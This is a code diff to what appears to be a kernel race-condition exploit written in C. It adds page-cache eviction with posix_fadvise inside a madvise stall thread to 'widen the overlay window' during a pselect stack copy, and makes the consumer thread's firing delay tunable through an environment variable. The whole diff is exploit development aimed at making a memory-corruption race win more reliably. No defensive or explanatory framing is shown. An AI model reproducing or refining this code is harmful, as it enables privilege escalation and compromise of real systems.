@@ -2,7 +2,10 @@
 
 #define SLIDE_MAX_ATTEMPTS 20
 #define SLIDE_CONSUME_DELAY 2000
-#define SLIDE_CONSUME_USEC 30000
+#define SLIDE_CONSUME_USEC_DEFAULT 1500
+#ifndef SLIDE_CONSUME_USEC
+#define SLIDE_CONSUME_USEC SLIDE_CONSUME_USEC_DEFAULT
+#endif
 #define SLIDE_PSELECT_NFDS PSELECT_ROUTE_NFDS
 #define SLIDE_PSELECT_PAD_BYTES 0
 #ifndef SLIDE_PSELECT_WORD_SHIFT
@@ -179,6 +182,7 @@ void open_slide_selected_fds(fd_set *in, fd_set *out, fd_set *ex, int ready_fd) 
 struct slide_stall_pack {
   void *page;
   size_t size;
+  int fd;
 };
 
 static void *slide_dontneed_out_page(void *arg) {
@@ -189,6 +193,11 @@ static void *slide_dontneed_out_page(void *arg) {
    */
   for (int i = 0; i < 200000; i++) {
     (void)madvise(p->page, p->size, MADV_DONTNEED);
+    if (p->fd >= 0) {
+      /* real page-cache eviction: the kernel's copy-out then takes a
+       * major fault -> F2FS read (~ms), widening the overlay window */
+      (void)posix_fadvise(p->fd, 0, 0, POSIX_FADV_DONTNEED);
+    }
   }
   return NULL;
 }
@@ -281,7 +290,7 @@ void slide_pselect_stack_copy(void) {
   errno = 0;
 
   // Start madvise stall thread if we have file-backed out page (like Wtrwx fops.c t878u_dontneed_out_page)
-  struct slide_stall_pack pack = {.page = out_page, .size = page_size};
+  struct slide_stall_pack pack = {.page = out_page, .size = page_size, .fd = stall_fd};
   pthread_t staller_thr;
   int thr_ok = 0;
   if (out_page != MAP_FAILED) {
@@ -342,6 +351,21 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
 
     seen = seq;
     atomic_store(&slide_consume_seen, seen);
+    {
+      static int consume_usec = -2;
+      if (consume_usec == -2) {
+        const char *v = getenv("SLIDE_CONSUME_USEC");
+        consume_usec = (v && *v) ? atoi(v) : SLIDE_CONSUME_USEC;
+      }
+      if (consume_usec > 0) {
+        usleep(consume_usec);
+      } else if (consume_usec == 0) {
+        /* fire immediately */
+      } else if (SLIDE_CONSUME_USEC) {
+        usleep(SLIDE_CONSUME_USEC);
+      }
+      goto consume_fire;
+    }
     if (SLIDE_CONSUME_USEC) {
       usleep(SLIDE_CONSUME_USEC);
     } else {
@@ -349,6 +373,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
         __asm__ volatile("yield" ::: "memory");
       }
     }
+consume_fire:
     if (atomic_load(&slide_consume_go) != seq) {
       int lost = atomic_load(&slide_consume_lost) + 1;
       atomic_store(&slide_consume_lost, lost);
